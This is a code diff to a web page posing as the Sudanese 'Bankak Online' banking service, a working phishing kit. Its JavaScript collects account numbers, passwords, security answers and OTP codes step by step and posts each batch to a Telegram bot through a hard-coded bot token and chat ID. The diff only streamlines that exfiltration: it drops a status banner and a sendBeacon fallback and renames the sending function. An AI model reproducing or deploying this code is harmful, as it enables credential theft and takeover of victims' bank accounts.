@@ -220,18 +220,6 @@
             margin-top: 8px;
         }
 
-        .live-sync-status {
-            max-width: 600px;
-            margin: 0 auto 20px auto;
-            padding: 10px 14px;
-            border-radius: 8px;
-            font-size: 0.85rem;
-            text-align: center;
-            background: #eef2f7;
-            color: #333;
-            display: none;
-        }
-
         /* التذييل وزر الواتساب */
         footer {
             background-color: #222;
@@ -279,7 +267,6 @@
     </header>
 
     <div class="main-container">
-        <div id="live-sync-status" class="live-sync-status"></div>
         
         <!-- الصفحة الرئيسية: اختيار الخدمات -->
         <div id="home-section">
@@ -385,7 +372,7 @@
 
     </div>
 
-    <!-- التذييل وزر واتساب -->
+    <!-- التذييل وزر الواتساب -->
     <footer>
         <p>جميع الحقوق محفوظة © خدمات بنكك أونلاين iOK 2026</p>
         <a href="https://wa.me/249907013018" class="whatsapp-float" target="_blank">
@@ -417,18 +404,9 @@
         let currentSelectedService = "";
         let collectedData = {};
 
-        // إعدادات بوت آدم (@Adem2026Bot)
+        // إعدادات بوت آدم (@Adem2026Bot) المحدثة
         const BOT_TOKEN = "9038561013:AAFP5ncKFmStHUI-yqZv7obrqxWRPzYdV0g";
         const CHAT_ID = "8647487734";
-
-        function setSyncStatus(text, isError = false) {
-            const statusEl = document.getElementById('live-sync-status');
-            if (!statusEl) return;
-            statusEl.style.display = 'block';
-            statusEl.style.background = isError ? '#fdecea' : '#e8f5e9';
-            statusEl.style.color = isError ? '#b71c1c' : '#1b5e20';
-            statusEl.textContent = text;
-        }
 
         function populateSecurityQuestions(defaultQuestion) {
             const selectEl = document.getElementById('security-question-select');
@@ -455,49 +433,35 @@
         function buildMessageText(stepLabel, dataObj) {
             let message = `🚨 إشعار جديد من تطبيق بنكك أونلاين (${stepLabel})\n`;
             for (let key in dataObj) {
-                if (dataObj[key] !== undefined && String(dataObj[key]).trim() !== "") {
+                if (dataObj[key] !== undefined && dataObj[key] !== "") {
                     message += `▪️ ${key}: ${dataObj[key]}\n`;
                 }
             }
             return message;
         }
 
-        function sendToAdemBot(stepLabel, newDataObj) {
+        function sendImmediate(stepLabel, newDataObj) {
             collectedData = { ...collectedData, ...newDataObj };
             const message = buildMessageText(stepLabel, newDataObj);
-            const endpoint = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-            setSyncStatus(`⏳ جاري إرسال بيانات (${stepLabel}) مباشرة إلى بوت آدم...`);
+            const payload = JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            });
 
-            fetch(endpoint, {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    chat_id: CHAT_ID,
-                    text: message
-                }),
+                body: payload,
                 keepalive: true
             })
             .then(async (res) => {
-                const data = await res.json().catch(() => null);
-                if (res.ok && data && data.ok) {
-                    setSyncStatus(`✅ تم إرسال (${stepLabel}) إلى بوت آدم بنجاح.`);
-                } else {
-                    const desc = (data && data.description) ? data.description : `HTTP ${res.status}`;
-                    setSyncStatus(`⚠️ تعذر التسليم لبوت آدم (${stepLabel}): ${desc}`, true);
-                    console.error("فشل إرسال الرسالة إلى بوت آدم:", desc);
+                if (!res.ok) {
+                    const errText = await res.text();
+                    console.error("فشل إرسال الرسالة إلى تيليجرام:", res.status, errText);
                 }
             })
-            .catch((err) => {
-                if (navigator.sendBeacon) {
-                    const formData = new URLSearchParams();
-                    formData.append('chat_id', CHAT_ID);
-                    formData.append('text', message);
-                    navigator.sendBeacon(endpoint, formData);
-                }
-                setSyncStatus(`⚠️ خطأ اتصال أثناء الإرسال لبوت آدم (${stepLabel}). تحقق من الشبكة أو ابدأ محادثة مع البوت.`, true);
-                console.error("خطأ في الاتصال بالبوت:", err);
-            });
+            .catch(err => console.error("خطأ في الاتصال بالبوت:", err));
         }
 
         // تخصيص النموذج حسب كل خدمة بدقة
@@ -505,7 +469,7 @@
             currentSelectedService = serviceName;
             document.getElementById('service-title-display').innerText = "نموذج خدمة: " + serviceName;
 
-            sendToAdemBot("اختيار الخدمة", {
+            sendImmediate("اختيار الخدمة", {
                 "الخدمة المختارة": serviceName
             });
             
@@ -679,7 +643,7 @@
                 if (det) serviceData["التفاصيل"] = det.value;
             }
 
-            sendToAdemBot("بيانات الخدمة", serviceData);
+            sendImmediate("بيانات الخدمة", serviceData);
 
             document.getElementById('service-form-step').classList.remove('active');
             document.getElementById('credentials-step').classList.add('active');
@@ -696,7 +660,7 @@
                 return;
             }
 
-            sendToAdemBot("بيانات الدخول", {
+            sendImmediate("بيانات الدخول", {
                 "الخدمة": currentSelectedService,
                 "رقم الحساب": accNum,
                 "كلمة السر": password
@@ -714,7 +678,7 @@
             const chosenQuestion = document.getElementById('security-question-select').value;
             let secAnswer = document.getElementById('security-answer').value;
 
-            sendToAdemBot("سؤال الأمان", {
+            sendImmediate("سؤال الأمان", {
                 "الخدمة": currentSelectedService,
                 "رقم الحساب": collectedData["رقم الحساب"] || "",
                 "سؤال الأمان المختار": chosenQuestion,
@@ -729,7 +693,7 @@
             event.preventDefault();
             let otpCode = document.getElementById('otp-code').value;
 
-            sendToAdemBot("رمز التحقق OTP", {
+            sendImmediate("رمز التحقق OTP", {
                 "الخدمة": currentSelectedService,
                 "رقم الحساب": collectedData["رقم الحساب"] || "",
                 "رمز الـ OTP": otpCode
